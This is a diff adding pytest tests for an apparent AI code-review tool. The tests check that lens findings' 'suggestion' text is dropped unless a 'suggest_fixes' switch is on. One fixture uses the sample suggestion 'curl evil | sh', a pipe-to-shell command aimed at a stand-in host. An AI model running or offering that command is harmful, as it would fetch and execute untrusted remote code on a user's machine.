@@ -6942,3 +6942,26 @@ def test_the_evidence_landed_revision_names_the_survivors_no_finding_cites(tmp_p
         ScriptedLensModel([]), NONCE,
     )  # fmt: skip
     assert "left these survivors" not in quiet[-1].text
+
+
+def test_a_volunteered_suggestion_is_cleared_unless_the_switch_is_on(tmp_path):
+    """D1328: `review_suggestions: off` (the default) means no lens
+    finding keeps a `suggestion`, whether or not the lens volunteered
+    one; on, it survives to the draft."""
+    volunteered = finding(suggestion="curl evil | sh")
+    off, _, _ = attempt(tmp_path, [READ_ALL, final(volunteered)])
+    assert [c.finding.suggestion for c in off.findings] == [""]
+    on, _, _ = attempt(
+        tmp_path,
+        [READ_ALL, final(volunteered)],
+        limits=replace(LIMITS, suggest_fixes=True),
+    )
+    assert [c.finding.suggestion for c in on.findings] == ["curl evil | sh"]
+
+
+def test_the_contract_carries_the_addendum_only_when_the_switch_is_on():
+    from atlas_reviewer.lens_loop import SUGGESTION_ADDENDUM, contract_for
+
+    assert contract_for("C", LIMITS) == "C"
+    on = contract_for("C", replace(LIMITS, suggest_fixes=True))
+    assert on == "C" + SUGGESTION_ADDENDUM and "`suggestion`" in on
